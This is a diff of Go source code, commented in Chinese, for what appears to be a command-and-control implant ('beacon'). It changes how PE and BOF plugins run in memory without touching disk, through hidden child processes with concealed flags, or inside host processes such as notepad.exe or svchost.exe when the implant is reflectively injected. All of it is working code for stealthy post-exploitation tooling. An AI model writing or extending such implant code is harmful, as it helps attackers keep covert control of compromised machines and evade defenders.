@@ -10,8 +10,10 @@ package main
 // 二进制的子进程（-run-plugin=pe），子进程在内存里映射并调用导出，结果经一条
 // 匿名管道（fd 3）回传 JSON。整条链路没有任何磁盘文件。
 //
-// 语义影响（已在交付说明里注明）：插件运行在子进程里，因此 BeaconGetProcessId
-// 等「进程身份」类 API 返回的是子进程的值，令牌/会话类操作也只作用于子进程。
+// 语义影响（已在交付说明里注明）：独立 exe 中插件运行在子进程里，因此
+// BeaconGetProcessId 等「进程身份」类 API 返回的是子进程的值，令牌/会话类操作
+// 也只作用于子进程。反射/注入实例里 os.Executable() 指向宿主 exe，无法安全起
+// 子进程，改由 runPEPluginRegistered 在宿主进程内执行（见 plugin.go）。
 
 import (
 	"encoding/binary"
@@ -29,7 +31,8 @@ import (
 //
 // BOF 在进程内执行，超时后**不中断**（原生代码无法安全抢占），只是把已收集的
 // 输出先回报并继续占用会话位——任务循环在别的 goroutine 里继续跑，心跳不受影响。
-// PE 在子进程里执行，超时直接杀掉子进程，会话位随之释放。
+// PE 在独立 exe 里走子进程隔离，超时直接杀掉子进程，会话位随之释放；反射/注入
+// 实例的 PE 回退进程内执行（runPEPluginRegistered），超时语义与 BOF 相同。
 const pluginRunTimeout = 60 * time.Second
 
 // childResult 是子进程回传的结果。
@@ -42,6 +45,9 @@ type childResult struct {
 // pluginChildFlag 是子进程模式的开关（隐藏参数）。
 const pluginChildFlag = "-run-plugin"
 
+// pluginChildEntryFlag 是子进程调用的插件入口参数（隐藏参数）。
+const pluginChildEntryFlag = "-run-plugin-entry"
+
 // childSentinel 是子进程回传结果的哨兵前缀。
 //
 // Windows 上的 os/exec **不支持 ExtraFiles**（"not supported by windows"），
@@ -52,12 +58,19 @@ const childSentinel = "XTRESULT:"
 // isolatedPE 在子进程里执行 PE 插件映像，返回输出。
 //
 // 镜像经 stdin 传给子进程，全程不落盘；子进程崩溃/挂死只影响本次任务。
+// 反射/注入实例回退为进程内执行（不能拿宿主 exe 当子进程）。
 func isolatedPE(image []byte, entry string, args []byte) (string, error) {
+	// 反射/注入实例不能再用 os.Executable()：它返回的是宿主 exe（notepad.exe /
+	// svchost.exe），子进程隔离会把宿主重新拉起来（甚至同 beacon_id 顶号）。
+	// 这种实例回退进程内映射执行。
+	if runningReflected() {
+		return runPEPlugin(image, entry, args)
+	}
 	exe, err := os.Executable()
 	if err != nil {
 		return "", fmt.Errorf("定位自身可执行文件失败：%w", err)
 	}
-	cmd := exec.Command(exe, pluginChildFlag+"=pe", "-run-plugin-entry="+entry)
+	cmd := exec.Command(exe, pluginChildFlag+"=pe", pluginChildEntryFlag+"="+entry)
 	hideChildCommand(cmd)
 	stdin, err := cmd.StdinPipe()
 	if err != nil {
@@ -131,13 +144,20 @@ func isolatedPE(image []byte, entry string, args []byte) (string, error) {
 //
 // 终止语义（规范 §3.5「Windows 落盘插件（exe 等）」行的同构处理）：PE 走子进程
 // 隔离，终止动作就是杀子进程。已知限制如实保留：子进程派生的子进程不被
-// 连带终止。
+// 连带终止。反射/注入实例回退到 runPEPluginRegistered（进程内映射执行，
+// 同 BOF 的登记/终止/单会话位语义）。
 func isolatedPERegistered(entry *pluginEntry, image []byte, entryName string, args []byte) (string, error) {
+	// 防御性回退：dispatch 层（runPluginWithRegistry）已按 runningReflected()
+	// 把反射实例路由到 runPEPluginRegistered；这里再兜一次，保证任何直接调用
+	// 也不会经 os.Executable() 启动宿主 exe。非反射实例仍走子进程隔离。
+	if runningReflected() {
+		return runPEPluginRegistered(entry, entryName, args, image)
+	}
 	exe, err := os.Executable()
 	if err != nil {
 		return "", fmt.Errorf("定位自身可执行文件失败：%w", err)
 	}
-	cmd := exec.Command(exe, pluginChildFlag+"=pe", "-run-plugin-entry="+entryName)
+	cmd := exec.Command(exe, pluginChildFlag+"=pe", pluginChildEntryFlag+"="+entryName)
 	hideChildCommand(cmd)
 	stdin, err := cmd.StdinPipe()
 	if err != nil {
